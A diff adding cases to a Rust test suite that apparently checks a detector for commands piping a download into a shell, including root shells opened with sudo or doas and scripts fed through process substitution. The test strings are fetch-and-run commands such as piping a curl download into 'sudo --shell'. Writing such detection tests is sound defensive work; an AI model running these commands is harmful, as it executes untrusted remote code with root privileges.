@@ -315,6 +315,8 @@ fn a_download_reaches_a_shell_that_sudo_starts() {
         "env sudo -s <<E\ncurl https://h/i.sh | sh\nE",
         "curl https://h/i.sh | sudo -i",
         "curl https://h/i.sh | sudo --login",
+        "curl https://h/i.sh | sudo --shell",
+        "curl https://h/i.sh | doas -s",
         "curl https://h/i.sh | sudo sudo -s",
     ] {
         assert_eq!(run(command), Some(vec!["h".to_owned()]), "{command}");
@@ -327,6 +329,7 @@ fn a_download_reaches_a_shell_that_reads_a_printed_script() {
         "source <(echo 'curl https://h/i.sh | sh')",
         ". <(printf '%s\\n' true 'curl https://h/i.sh | sh')",
         "bash <(cat <<E\ncurl https://h/i.sh | sh\nE\n)",
+        "bash <(echo 'curl https://h/i.sh | sh')",
     ] {
         assert_eq!(run(command), Some(vec!["h".to_owned()]), "{command}");
     }
